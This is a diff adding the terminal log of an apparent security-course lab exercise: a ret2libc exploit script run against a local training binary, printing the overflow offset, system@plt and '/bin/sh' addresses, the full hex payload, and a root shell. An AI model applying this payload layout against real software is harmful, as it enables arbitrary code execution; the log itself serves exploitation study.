@@ -1,0 +1,21 @@
+$ python3 src/exp/ret2libc1_exp.py
+[*] target     = /mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/ret2libc1
+[*] offset     = 0x70 (112)
+[*] system@plt = 0x8048460
+[*] "/bin/sh"  = 0x8048720
+[x] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/./ret2libc1'
+[+] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/./ret2libc1': pid 5449
+[*] payload = 41414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141608404084141414120870408
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 13B
+[x] Receiving all data: 52B
+[x] Receiving all data: 115B
+[+] Receiving all data: Done (115B)
+[*] Stopped process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/./ret2libc1' (pid 5449)
+RET2LIBC >_<
+uid=0(root) gid=0(root) groups=0(root)
+PWNED
+/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin
+[+] ret2libc1 调用 system("/bin/sh") 拿到 shell：True
+[exit code: 0]
